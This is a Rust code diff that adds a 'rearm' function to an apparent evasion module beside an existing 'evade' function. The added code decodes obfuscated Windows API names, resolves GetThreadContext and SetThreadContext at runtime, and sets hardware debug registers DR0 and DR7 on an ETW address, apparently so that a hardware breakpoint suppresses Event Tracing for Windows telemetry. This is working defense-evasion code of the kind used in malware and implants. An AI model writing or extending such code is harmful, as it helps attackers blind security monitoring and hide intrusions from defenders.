@@ -91,6 +91,59 @@ pub fn evade() {
     unsafe { let _ = setup(); }
 }
 
+pub fn rearm() {
+    unsafe { let _ = rearm_dr0(); }
+}
+
+unsafe fn rearm_dr0() -> windows::core::Result<()> {
+    let addr = ETW_ADDR;
+    if addr == 0 { return Ok(()); }
+
+    let k32_name = dec(&OBF_K32);
+    let h_k32 = GetModuleHandleA(PCSTR(k32_name.as_ptr()))?;
+
+    let n_ctx = dec(&OBF_GET_CTX);
+    let get_ctx: FnGetCtx = std::mem::transmute(
+        GetProcAddress(h_k32, PCSTR(n_ctx.as_ptr()))
+            .ok_or_else(windows::core::Error::from_win32)?,
+    );
+    let n_sctx = dec(&OBF_SET_CTX);
+    let set_ctx: FnSetCtx = std::mem::transmute(
+        GetProcAddress(h_k32, PCSTR(n_sctx.as_ptr()))
+            .ok_or_else(windows::core::Error::from_win32)?,
+    );
+    let n_thr = dec(&OBF_CUR_THR);
+    let get_cur_thr: FnGetCurThr = std::mem::transmute(
+        GetProcAddress(h_k32, PCSTR(n_thr.as_ptr()))
+            .ok_or_else(windows::core::Error::from_win32)?,
+    );
+
+    let thread = get_cur_thr();
+
+    #[repr(C, align(16))]
+    struct Ctx([u8; CTX_SIZE]);
+    let mut ctx = Ctx([0u8; CTX_SIZE]);
+    let p = ctx.0.as_mut_ptr();
+
+    *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
+
+    if get_ctx(thread, p) == 0 {
+        return Ok(());
+    }
+
+    let current_dr0 = *(p.add(OFF_DR0) as *const u64);
+    if current_dr0 == addr {
+        return Ok(());
+    }
+
+    *(p.add(OFF_DR0) as *mut u64) = addr;
+    let dr7 = *(p.add(OFF_DR7) as *const u64);
+    *(p.add(OFF_DR7) as *mut u64) = (dr7 & !0x000F_0003) | 0x0000_0001;
+
+    set_ctx(thread, p);
+    Ok(())
+}
+
 // ── Dynamic API types ────────────────────────────────────────────────────────
 
 type FnAddVeh     = unsafe extern "system" fn(u32, unsafe extern "system" fn(*mut c_void) -> i32) -> *mut c_void;
